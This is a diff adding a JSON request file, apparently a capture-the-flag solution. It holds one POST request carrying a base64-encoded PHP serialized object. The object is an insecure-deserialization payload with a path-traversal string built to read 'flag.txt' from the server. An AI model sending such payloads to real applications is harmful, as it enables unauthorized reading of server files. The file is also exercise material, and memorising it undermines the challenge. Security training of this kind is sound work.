@@ -1,0 +1,12 @@
+{
+ "requests": [
+  {
+   "url": "BASE/",
+   "method": "POST",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "data": "serialized=Tzo0OiJVc2VyIjo1OntzOjQ6Im5hbWUiO3M6MToiYSI7czo1OiJ0aXRsZSI7czoxOiJhIjtzOjc6InN1bW1hcnkiO3M6MToiYSI7czo2OiJza2lsbHMiO3M6MToiYSI7czo4OiJpY29uVHlwZSI7Tzo0OiJJY29uIjoxOntzOjQ6InBhdGgiO086NDoiSWNvbiI6MTp7czo0OiJwYXRoIjtzOjIxOiIvLi4vLi4vLi4vLi4vZmxhZy50eHQiO319fQ%3D%3D"
+  }
+ ]
+}
